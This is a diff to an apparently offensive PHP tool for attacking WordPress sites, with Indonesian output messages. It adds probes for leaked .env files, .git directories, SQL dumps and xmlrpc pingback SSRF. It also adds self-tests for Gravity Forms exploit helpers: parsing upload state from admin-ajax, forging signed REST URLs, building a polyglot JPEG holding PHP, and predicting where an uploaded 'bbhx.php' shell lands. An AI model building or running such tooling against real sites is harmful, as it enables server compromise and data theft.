@@ -51,6 +51,10 @@ function cmd_scan(Http $h, array $opts) {
     if ($misc['debug_log']) ok('wp-content/debug.log bocor'); else dim('debug.log aman');
     if ($misc['config_backups']) ok('backup wp-config bocor: ' . implode(', ', $misc['config_backups']));
     else dim('backup wp-config aman');
+    if (!empty($misc['env'])) ok('.env bocor (cred/reference kebaca)'); else dim('.env aman');
+    if (!empty($misc['git'])) ok('.git bocor (HEAD/config -> repo bisa di-restore)'); else dim('.git aman');
+    if (!empty($misc['sql'])) ok('SQL dump bocor: ' . implode(', ', $misc['sql'])); else dim('SQL dump aman');
+    if (!empty($misc['pingback'])) ok('xmlrpc pingback.ping aktif (SSRF: server fetch source URL)');
 
     $hits = vuln_hits($plugins, $wp['version'], $themes);
     record('vulns', $hits);
@@ -112,6 +116,10 @@ function cmd_vuln(Http $h, array $opts) {
     if (count($users)) ok('user enumeration: ' . implode(', ', array_keys($users))); else dim('user enumeration: tidak bisa');
     if ($misc['debug_log']) ok('debug.log bocor'); else dim('debug.log aman');
     if ($misc['config_backups']) ok('backup config: ' . implode(', ', $misc['config_backups'])); else dim('backup config: aman');
+    if (!empty($misc['env'])) ok('.env bocor'); else dim('.env aman');
+    if (!empty($misc['git'])) ok('.git bocor (HEAD/config)'); else dim('.git aman');
+    if (!empty($misc['sql'])) ok('SQL dump bocor: ' . implode(', ', $misc['sql'])); else dim('SQL dump aman');
+    if (!empty($misc['pingback'])) ok('xmlrpc pingback.ping aktif (SSRF)');
     $wfm = wfm_check($h, $plugins);
     record('wp_file_manager', $wfm);
     print_wfm($wfm);
@@ -1988,10 +1996,10 @@ function cmd_selftest() {
         : bad('activitypub helpers: poly=' . var_export($okApPoly, true) . ' lint=' . $rc4 . ' url=' . var_export($okApUrl, true) . ' img=' . var_export($okApImg, true)));
     // 10g) gravityforms: matching versi + state hash + parse form + filter rung + parse respons async
     $gfHits = array_column(vuln_hits(['gravityforms' => ['version' => '3.2.1']], null), 'slug');
-    $gfSafe = vuln_hits(['gravityforms' => ['version' => '3.2.2']], null);
+    $gfSafe = vuln_hits(['gravityforms' => ['version' => '3.2.3']], null);
     $gfSafe2 = vuln_hits(['gravityforms' => ['version' => '3.3.0']], null);
     (in_array('gravityforms', $gfHits) && empty($gfSafe) && empty($gfSafe2))
-        ? ok('vuln: gravityforms 3.2.1 kena, 3.2.2/3.3.0 tidak (hardening gate)')
+        ? ok('vuln: gravityforms 3.2.1 kena, 3.2.3/3.3.0 tidak (patched)')
         : bad('vuln: gravityforms matching versi salah');
     $gfStateJson = json_encode(['form_id' => '7d991c557974487d4a9e6994dac13eec', 'url' => ['aaa', 'bbb'], 'form_id2' => 'x']);
     $gfState = base64_encode(json_encode([$gfStateJson, 'sig123', 1798728597]));
@@ -2053,6 +2061,46 @@ function cmd_selftest() {
         && ($gfAsyncBad['ok'] ?? true) === false
         && starts_with($gfPoly, "\xFF\xD8") && has($gfPoly, '<?php') && has($gfPoly, 'bbhx');
     $okGfAsync ? ok('gf async parse + polyglot JPEG OK') : bad('gf async/polyglot: ' . json_encode([$gfAsync, $gfAsyncBad]));
+    // 10g2) gravityforms CVE-2026-121566/118130: vuln matching + oracle state parse + REST signed URL + cpi landing + post_image parse
+    $gfCves2 = array_column(vuln_hits(['gravityforms' => ['version' => '3.2.2']], null), 'cve');
+    $gfCves3 = array_column(vuln_hits(['gravityforms' => ['version' => '3.2.3']], null), 'cve');
+    (in_array('CVE-2026-121566', $gfCves2, true) && in_array('CVE-2026-118130', $gfCves2, true)
+        && !in_array('CVE-2026-19513', $gfCves2, true) && empty($gfCves3))
+        ? ok('vuln: gravityforms 3.2.2 kena 121566+118130 (19513 udh ditambal 3.2.2), 3.2.3 bersih')
+        : bad('vuln: gravityforms cve 121566/118130 matching: ' . json_encode([$gfCves2, $gfCves3]));
+    $gfAjaxBody = '<!-- gf:json_start -->' . json_encode(['success' => true, 'data' => ['form_markup' =>
+        "<input type='hidden' name='state_2' value='" . base64_encode(json_encode([json_encode(['form_id' => 'abc', 'url' => ['aaa', 'bbb']]), 'sig', 1])) . "' />"]]) . '<!-- gf:json_end -->';
+    $gfOraUrl = gf_oracle_state_url($gfAjaxBody, 2);
+    (is_array($gfOraUrl) && ($gfOraUrl[1] ?? '') === 'bbb' && gf_oracle_state_url('<html>x</html>', 2) === null)
+        ? ok('gf_oracle_state_url OK (parse state url [full,base] dri respons admin-ajax; tanpa state -> null)')
+        : bad('gf_oracle_state_url: ' . var_export($gfOraUrl, true));
+    $gfSigned = gf_rest_signed_url('http://x.test', 'forms/1', 'GET', 'pub123', 'priv456', 1700000000);
+    $gfQ = [];
+    parse_str((string) parse_url($gfSigned, PHP_URL_QUERY), $gfQ);
+    $gfSigExp = base64_encode(hash_hmac('sha1', 'pub123:GET:forms/1:1700000000', 'priv456', true));
+    (($gfQ['gfapi_route'] ?? '') === 'forms/1' && ($gfQ['api_key'] ?? '') === 'pub123'
+        && (int) ($gfQ['expires'] ?? 0) === 1700000000 && ($gfQ['signature'] ?? '') === $gfSigExp)
+        ? ok('gf_rest_signed_url OK (gfapi_route+api_key+expires+HMAC-SHA1 signature)')
+        : bad('gf_rest_signed_url: ' . json_encode($gfQ));
+    $gfCfg = ['form_id' => '2', 'dir_hash' => 'deadbeef'];
+    $gfCpi = gf_cpi_landing_urls('http://x.test/wp-content/uploads', $gfCfg, 'bbhx', 'php');
+    $gfYm = date('Y/m');
+    (($gfCpi[0] ?? '') === 'http://x.test/wp-content/uploads/' . $gfYm . '/bbhx.php'
+        && in_array('http://x.test/wp-content/uploads/gravity_forms/2-deadbeef/' . $gfYm . '/bbhx.php', $gfCpi, true))
+        ? ok('gf_cpi_landing_urls OK (media <Y>/<M> duluan + gravity_forms <y>/<m>)')
+        : bad('gf_cpi_landing_urls: ' . json_encode($gfCpi));
+    $gfPicHtml = "<form method='post' id='gform_5' action='/?p=5' data-formid='5' novalidate>"
+        . "<input type='hidden' name='state_5' value='" . base64_encode(json_encode([json_encode(['form_id' => 'ffff000011112222']), 's', 1])) . "' />"
+        . "<div class='ginput_container ginput_container_post_image gform-grid-row'><span><input name='input_2' id='input_2_2' type='file' aria-describedby='gfield_upload_rules_5_2' /></span>"
+        . "<span id='gfield_upload_rules_5_2'>Accepted file types: php.</span></div>"
+        . "<input name='input_3' type='text' aria-required='true' /></form>";
+    $gfpic = gf_parse_forms($gfPicHtml, 'http://x/?p=5');
+    (count($gfpic) === 1 && (int) ($gfpic[0]['post_image_field'] ?? 0) === 2
+        && ($gfpic[0]['dir_hash'] ?? '') === 'ffff000011112222'
+        && ($gfpic[0]['rules_allowed'] ?? []) === ['php']
+        && ($gfpic[0]['values']['input_3'] ?? '') === 'bbhx')
+        ? ok('gf_parse_forms post_image OK (post_image_field=2, state hash, rules php, required dummy)')
+        : bad('gf_parse_forms post_image: ' . json_encode($gfpic));
     // 10h) wp-rocket: matching versi + beacon data parse + hosted link + font URL + lint server TLS
     $wrHits = array_column(vuln_hits(['wp-rocket' => ['version' => '3.24.1']], null), 'slug');
     $wrSafe = vuln_hits(['wp-rocket' => ['version' => '3.24.2']], null);
